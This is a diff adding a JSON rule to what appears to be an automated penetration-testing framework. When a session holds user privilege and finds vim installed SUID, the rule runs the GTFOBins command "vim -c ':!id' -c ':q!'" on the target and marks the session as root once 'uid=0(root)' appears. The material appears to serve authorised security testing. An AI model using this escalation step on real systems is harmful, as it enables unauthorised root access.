@@ -1,0 +1,55 @@
+{
+  "id": "DD-ESC-SUID-VIM-001",
+  "name": "SUID vim yields a root identity",
+  "phase": "escalate",
+  "severity": "high",
+  "tags": [
+    "privesc",
+    "suid",
+    "gtfobins",
+    "vim"
+  ],
+  "oracle": "stdout contains uid=0(root) after the SUID payload",
+  "references": [
+    "https://gtfobins.github.io/gtfobins/vim/"
+  ],
+  "when": {
+    "all": [
+      {
+        "fact": "session.privilege",
+        "op": "eq",
+        "value": "user"
+      },
+      {
+        "fact": "host.suid",
+        "op": "contains",
+        "value": "/usr/local/bin/vim"
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-privesc",
+      "kind": "privesc",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "vim -c ':!id' -c ':q!'",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "root",
+      "from": "stdout",
+      "regex": "uid=0\\(root\\)"
+    }
+  ],
+  "emit": {
+    "session": {
+      "privilege": "root"
+    }
+  },
+  "node": "privesc"
+}
